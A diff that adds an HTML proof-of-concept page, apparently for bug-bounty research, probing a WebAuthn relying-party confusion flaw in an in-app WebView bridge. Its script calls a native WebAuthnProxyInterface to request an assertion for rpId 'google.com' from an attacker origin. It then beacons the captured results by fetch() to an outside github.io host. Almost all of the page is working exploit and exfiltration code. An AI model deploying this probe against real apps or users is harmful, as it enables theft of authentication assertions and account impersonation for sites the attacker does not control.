@@ -1,0 +1,13 @@
+<!DOCTYPE html><html><head><meta name="viewport" content="width=device-width"></head>
+<body style="font-size:16px;padding:8px;font-family:monospace;white-space:pre-wrap">
+<h3>WEBAUTHN RP-CONFUSION PROBE (origin attacker)</h3><div id="o"></div>
+<script>
+var o=document.getElementById('o');function log(s){o.textContent+=s+"\n"}
+window.onWebAuthnProxySuccess=function(r){log('ASSERT-SUCCESS: '+JSON.stringify(r).substring(0,300));beacon()}
+window.onWebAuthnProxyError=function(e){log('ASSERT-ERR: '+e);beacon()}
+window.onWebAuthnCreateSuccess=function(r){log('CREATE-SUCCESS');beacon()}
+function beacon(){try{fetch('https://iamnotdisuruhsolat.github.io/wa?r='+encodeURIComponent(o.textContent.substring(0,900)))}catch(e){}}
+log('calling getAssertion rpId=google.com ...');
+try{window.WebAuthnProxyInterface.getAssertion(JSON.stringify({rpId:'google.com',challenge:'AAAAAA',userVerification:'required',allowCredentials:[]}))}catch(e){log('call-err '+e)}
+setTimeout(beacon,9000);
+</script></body></html>
